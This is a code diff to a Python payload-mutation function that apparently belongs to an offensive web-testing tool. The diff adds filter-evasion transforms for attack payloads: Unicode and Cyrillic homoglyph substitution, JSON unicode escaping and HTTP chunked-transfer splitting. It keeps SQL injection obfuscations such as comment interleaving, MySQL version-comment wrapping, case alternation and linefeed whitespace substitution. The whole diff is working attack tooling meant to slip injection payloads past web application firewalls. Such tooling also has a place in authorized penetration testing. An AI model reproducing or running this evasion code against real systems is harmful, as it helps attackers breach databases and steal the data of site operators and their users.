@@ -112,15 +112,52 @@ def mutate_payload(
     vuln_type: str = "SQLI",
     strategy: str = "ALL"
 ) -> Dict[str, Any]:
-    """Generates multiple obfuscated, evasive mutations for a raw payload based on vulnerability type."""
+    """Generates multiple obfuscated, evasive mutations for a raw payload based on vulnerability type and strategy."""
     clean_payload = raw_payload.strip()
     vuln_upper = (vuln_type or "SQLI").upper()
     strat_upper = (strategy or "ALL").upper()
 
     mutations = []
 
-    if "SQL" in vuln_upper:
-        # 1. Inline comment interleaving
+    # 1. Unicode Homoglyph Normalization Evasion
+    if strat_upper in ("UNICODE", "HOMOGLYPH", "ALL"):
+        homoglyphs = {
+            'S': '\uFF33', 'E': '\u0415', 'L': '\uFF2C', 'C': '\u0421', 'T': '\uFF34',
+            'F': '\uFF26', 'R': '\uFF32', 'O': '\u041E', 'M': '\uFF2D', 'U': '\uFF35',
+            'N': '\uFF2E', 'I': '\u0406', "'": '\uFF07', " ": "\u3000",
+            's': '\uFF53', 'e': '\u0435', 'l': '\uFF4C', 'c': '\u0441', 't': '\uFF54',
+            'f': '\uFF46', 'r': '\uFF52', 'o': '\u043E', 'm': '\uFF4D', 'u': '\uFF55',
+            'n': '\uFF4E', 'i': '\u0456'
+        }
+        u_payload = "".join([homoglyphs.get(ch, ch) for ch in clean_payload])
+        mutations.append({
+            "name": "Unicode Homoglyph Obfuscation",
+            "description": "Substitutes ASCII keywords with unicode/Cyrillic homoglyphs normalized by backend runtimes",
+            "payload": u_payload
+        })
+
+    # 2. JSON Unicode Escape Evasion
+    if strat_upper in ("JSON_ESCAPE", "JSON", "ALL"):
+        json_esc = "".join([f"\\u{ord(c):04x}" if not c.isalnum() else c for c in clean_payload])
+        mutations.append({
+            "name": "JSON Unicode Escape",
+            "description": "Encodes special characters and quotes into 6-character \\u00XX hex literals",
+            "payload": json_esc
+        })
+
+    # 3. HTTP Chunked Transfer Encoding Evasion
+    if strat_upper in ("CHUNKED", "CHUNK", "TRANSFER_ENCODING", "ALL"):
+        chunk_size = 3
+        chunks = [clean_payload[i:i + chunk_size] for i in range(0, len(clean_payload), chunk_size)]
+        chunked_body = "".join([f"{len(c):x}\r\n{c}\r\n" for c in chunks]) + "0\r\n\r\n"
+        mutations.append({
+            "name": "Chunked Transfer Encoding Split",
+            "description": "Splits payload into HTTP chunked fragments with hex chunk lengths terminating in 0\\r\\n\\r\\n",
+            "payload": chunked_body
+        })
+
+    if "SQL" in vuln_upper and strat_upper in ("ALL", "SQL", "SQLI"):
+        # Inline comment interleaving
         c1 = re.sub(r'\s+', '/**/', clean_payload)
         mutations.append({
             "name": "Comment Interleaving",
@@ -128,7 +165,7 @@ def mutate_payload(
             "payload": c1
         })
 
-        # 2. MySQL version comment wrapper
+        # MySQL version comment wrapper
         c2 = re.sub(r'\b(SELECT|UNION|FROM|WHERE|OR|AND)\b', r'/*!50000\1*/', clean_payload, flags=re.IGNORECASE)
         mutations.append({
             "name": "MySQL Version Comment Obfuscation",
@@ -136,7 +173,7 @@ def mutate_payload(
             "payload": c2
         })
 
-        # 3. Random case alternation
+        # Random case alternation
         def random_case(text):
             return "".join([c.upper() if i % 2 == 0 else c.lower() for i, c in enumerate(text)])
         c3 = re.sub(r'\b(SELECT|UNION|ALL|FROM|WHERE|AND|OR|SLEEP|BENCHMARK|ORDER BY)\b',
@@ -147,7 +184,7 @@ def mutate_payload(
             "payload": c3
         })
 
-        # 4. Whitespace substitute (URL newline / tab)
+        # Whitespace substitute (URL newline / tab)
         c4 = re.sub(r'\s+', '%0a', clean_payload)
         mutations.append({
             "name": "URL Linefeed Whitespace",
